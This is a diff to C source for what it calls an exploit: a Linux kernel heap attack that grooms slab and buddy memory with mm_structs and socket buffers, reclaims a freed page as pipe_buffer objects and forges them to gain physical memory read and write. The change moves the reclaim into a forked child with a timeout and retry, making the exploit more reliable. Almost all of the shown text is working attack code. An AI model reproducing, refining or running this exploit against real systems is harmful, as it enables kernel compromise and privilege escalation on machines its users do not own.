@@ -1,4 +1,5 @@
 #include "common.h"
+#include <poll.h>
 
 #define PIPE_SHAPE_ROUNDS 0
 #define PHYSRW_PROOF_OFF 0x7000
@@ -44,6 +45,9 @@
 #define RECLAIM_ATTEMPTS 12
 #define PIPE_STAGE2_SLOTS 16
 #define SLOT_FILL_COUNT 16
+/* Upper bound for how long the pipe-reclaim child may take before the
+ * parent gives up, kills it, and lets the retry loop run again. */
+#define PIPE_PREPARE_TIMEOUT_MS_DEFAULT 30000
 
 static int pipe_objects_ready;
 static int pipe_fds_n[PIPE_N_COUNT][2];
@@ -168,7 +172,7 @@ void shape_pipe_cache(void) {
  * sk_buff release creates a new slab from buddy HEAD (LIFO), so the
  * just-freed reclaim page is always taken.
  */
-uintptr_t prepare_pipe_buffer_page(void) {
+uintptr_t prepare_pipe_buffer_page_child(void) {
   struct mm_ctx prep, spray, pre, post;
   size_t objs_per_slab = (PAGE_SIZE << MM_ORDER) / MM_STRUCT_SZ;
 
@@ -178,27 +182,6 @@ uintptr_t prepare_pipe_buffer_page(void) {
   init_ctx(&post, objs_per_slab);
 
   sk_buff_init();
-
-  /*
-   * Raise RLIMIT_MEMLOCK to allow larger pipe sizes.
-   * PIPE_STAGE2_SLOTS=16 needs 64KB pipe capacity.
-   */
-  {
-    struct rlimit rlim;
-    SYSCHK(getrlimit(RLIMIT_MEMLOCK, &rlim));
-    rlim.rlim_cur = rlim.rlim_max;
-    SYSCHK(setrlimit(RLIMIT_MEMLOCK, &rlim));
-  }
-
-  /* Create reclaim pipes + drain socketpairs (objects sent in stage 2) */
-  for (size_t i = 0; i < PIPE_RECLAIM; i++)
-    make_pipe_object(pipe_fds_reclaim[i]);
-  for (size_t i = 0; i < PIPE_DRAIN; i++)
-    sk_buff_prepare(sk_drain_svs[i]);
-  for (int i = 0; i < SLOT_FILL_COUNT; i++)
-    sk_buff_prepare(sk_fill_svs[i]);
-  sk_drain_ready = 1;
-  pipe_objects_ready = 1;
 
   /* Allocate prepare + spray mm_structs */
   for (size_t i = 0; i < prep.mm_cnt; i++) {
@@ -254,7 +237,7 @@ uintptr_t prepare_pipe_buffer_page(void) {
    * (Includes the 12 former "PCP drain" allocations — see the comment
    * at BUDDY_DRAIN_COUNT.)
    */
-  static int buddy_drain_sv[BUDDY_DRAIN_COUNT][2];
+  static int buddy_drain_sv[BUDDY_DRAIN_COUNT][2] = {{-1}};
   for (int i = 0; i < BUDDY_DRAIN_COUNT; i++) {
     sk_buff_prepare(buddy_drain_sv[i]);
     if (MM_ORDER == 2)
@@ -264,7 +247,7 @@ uintptr_t prepare_pipe_buffer_page(void) {
   }
 
   /* Prepare reclaim sk_buffs */
-  static int reclaim_svs[RECLAIM_ATTEMPTS][2];
+  static int reclaim_svs[RECLAIM_ATTEMPTS][2] = {{-1}};
   for (int r = 0; r < RECLAIM_ATTEMPTS; r++)
     sk_buff_prepare(reclaim_svs[r]);
 
@@ -365,7 +348,84 @@ uintptr_t prepare_pipe_buffer_page(void) {
   return base;
 }
 
+uintptr_t prepare_pipe_buffer_page(void) {
+  /* Parent-side setup. The reclaim pipe/socket fds are created HERE so
+   * the forked child inherits them (the kernel pipe_buffer objects are
+   * shared); the parent needs pipe_fds_reclaim afterwards for the
+   * physrw primitives. The MEMLOCK raise is inherited by the child. */
+  {
+    struct rlimit rlim;
+    SYSCHK(getrlimit(RLIMIT_MEMLOCK, &rlim));
+    rlim.rlim_cur = rlim.rlim_max;
+    SYSCHK(setrlimit(RLIMIT_MEMLOCK, &rlim));
+  }
+  for (size_t i = 0; i < PIPE_RECLAIM; i++)
+    make_pipe_object(pipe_fds_reclaim[i]);
+  for (size_t i = 0; i < PIPE_DRAIN; i++)
+    sk_buff_prepare(sk_drain_svs[i]);
+  for (int i = 0; i < SLOT_FILL_COUNT; i++)
+    sk_buff_prepare(sk_fill_svs[i]);
+  sk_drain_ready = 1;
+  pipe_objects_ready = 1;
+
+  int result_pipe[2];
+  SYSCHK(pipe(result_pipe));
+  pid_t child = SYSCHK(fork());
+  if (child == 0) {
+    SYSCHK(close(result_pipe[0]));
+    uintptr_t base = prepare_pipe_buffer_page_child();
+    errno = 0;
+    ssize_t wr = write(result_pipe[1], &base, sizeof(base));
+    pr_info("pipe page child report base=%016zx wr=%zd errno=%d\n",
+            base, wr, errno);
+    SYSCHK(close(result_pipe[1]));
+    /* Keep the reclaimed page (and all inherited fds) alive until the
+     * parent is done with physrw; the parent kills us on reset/exit. */
+    if (base != 0) {
+      for (;;) {
+        sleep(60);
+      }
+    }
+    _exit(0);
+  }
+
+  pipe_prepare_child = child;
+  SYSCHK(close(result_pipe[1]));
+
+  /* Wait for the child's report with a timeout: a reclaim that stalls
+   * (previously hung the whole exploit in-process) now becomes a
+   * recoverable failure — kill the child and let the retry loop run. */
+  uintptr_t base = 0;
+  int timeout_ms = env_int_range("PIPE_PREPARE_TIMEOUT_MS",
+                                 PIPE_PREPARE_TIMEOUT_MS_DEFAULT, 1000, 300000);
+  struct pollfd pfd = { .fd = result_pipe[0], .events = POLLIN };
+  int pr = poll(&pfd, 1, timeout_ms);
+  if (pr <= 0) {
+    pr_warning("pipe page child timed out after %dms, killing\n", timeout_ms);
+    kill(child, SIGKILL);
+    waitpid(child, NULL, 0);
+    pipe_prepare_child = -1;
+    close(result_pipe[0]);
+    return 0;
+  }
+  ssize_t got = read(result_pipe[0], &base, sizeof(base));
+  close(result_pipe[0]);
+  if (got != (ssize_t)sizeof(base)) {
+    pr_warning("pipe page child did not report base (got=%zd)\n", got);
+    return 0;
+  }
+  return base;
+}
+
 void reset_pipe_attempt(void) {
+  /* Kill the keep-alive reclaim child first (it holds inherited copies
+   * of every fd, so closing ours below would otherwise leak the kernel
+   * pipe/skb objects and the reclaimed page stays pinned). */
+  if (pipe_prepare_child > 0) {
+    kill(pipe_prepare_child, SIGKILL);
+    waitpid(pipe_prepare_child, NULL, 0);
+    pipe_prepare_child = -1;
+  }
   if (pipe_objects_ready) {
     for (size_t i = 0; i < PIPE_RECLAIM; i++) {
       close(pipe_fds_reclaim[i][0]);
@@ -517,8 +577,9 @@ int pipe_reclaim_cache_gate(int fd) {
 
 int read_pipe_slab(int fd, uintptr_t base, unsigned char *slab) {
   for (size_t off = 0; off < PIPE_SLAB_SIZE; off += PIPE_SCAN_CHUNK) {
-    if (kernel_read_data(fd, base + off, slab + off, PIPE_SCAN_CHUNK) !=
-        PIPE_SCAN_CHUNK) {
+    ssize_t got = kernel_read_data(fd, base + off, slab + off, PIPE_SCAN_CHUNK);
+    pr_debug("read_pipe_slab off=0x%zx got=%zd\n", off, got);
+    if (got != PIPE_SCAN_CHUNK) {
       return 0;
     }
   }
@@ -733,7 +794,7 @@ void forge_pipe_buffers_on_page(
   pb.ops = pipe_buf_ops_addr();
   pb.flags = PIPE_BUF_FLAG_CAN_MERGE;
 
-  for (size_t off = 0; off < PIPE_SLAB_SIZE; off += PIPE_OBJECT_SIZE) {
+  for (size_t off = 0; off < PIPE_SLAB_SIZE; off += KMALLOC_PIPE_OBJ_SIZE) {
     kernel_write_data(fd, base + off, &pb, sizeof(pb));
   }
 }
@@ -813,6 +874,7 @@ int install_pipe_physrw(int fd) {
   for (size_t i = 0; i < PIPE_RECLAIM; i++) {
     SYSCHK(write(pipe_fds_reclaim[i][1], marker, i + 1));
   }
+  pr_debug("phys step markers written (PIPE_RECLAIM=%d)\n", PIPE_RECLAIM);
 
   int found = find_pipe_buffer(fd, pipebuf_page_base);
   pr_debug("phys step pipe probe found=%d pipebuf=%016zx idx=%d scan=%d/%d/%d\n",
